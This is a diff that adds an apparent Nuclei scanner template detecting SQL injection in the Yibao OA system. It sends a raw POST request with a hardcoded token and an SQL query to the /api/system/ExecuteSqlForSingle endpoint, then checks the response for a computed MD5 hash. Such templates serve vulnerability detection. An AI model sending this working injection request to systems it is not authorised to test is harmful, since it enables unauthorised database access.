@@ -1,0 +1,36 @@
+id: yibao-sqli
+info:
+  name: Yibao OA System - SQL Injection
+  severity: high
+  tags:
+  - yiboo
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /api/system/ExecuteSqlForSingle HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    token=zxh&sql=select substring(sys.fn_sqlvarbasetostr(HashBytes(''MD5'',''{{num}}'')),3,32)&strParameters
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - data":"{{md5({{num}})}}
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
